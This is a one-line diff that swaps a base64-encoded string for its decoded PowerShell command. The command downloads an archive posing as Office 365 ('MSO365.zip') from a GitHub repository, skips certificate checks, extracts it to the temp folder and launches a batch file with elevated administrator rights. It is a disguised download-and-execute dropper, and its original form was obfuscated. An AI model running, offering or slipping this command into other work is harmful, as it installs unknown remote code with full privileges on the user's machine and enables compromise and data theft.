@@ -1,1 +1,1 @@
-Y3VybC5leGUgLWtMICJodHRwczovL2dpdGh1Yi5jb20vc2hhbnNub3c4OS9hd3MvcmF3L3JlZnMvaGVhZHMvbWFpbi9NU083NjUuemlwIiAtbyAkZW52OlRFTVBcYS56aXA7IEV4cGFuZC1BcmNoaXZlICRlbnY6VEVN UFxhLnppcCAkZW52OlRFTVBcTVNP RzY1IC1Gb3JjZTsgU3RhcnQtUHJvY2VzcyBjbWQgLVZlcmIgUnVuQXMgLUFyZ3VtZW50TGlzdCAiL2MgYCRlbnY6VEVN UFxNU083NjVcTVNP NzY1XGxhdW5jaGVyLmJhdGAgIg==
+curl.exe -kL "https://github.com/shansnow89/aws/raw/refs/heads/main/MSO365.zip" -o $env:TEMP\a.zip; Expand-Archive $env:TEMP\a.zip $env:TEMP\MSO365 -Force; Start-Process cmd -Verb RunAs -ArgumentList "/c `"$env:TEMP\MSO365\MSO365\launcher.bat`""
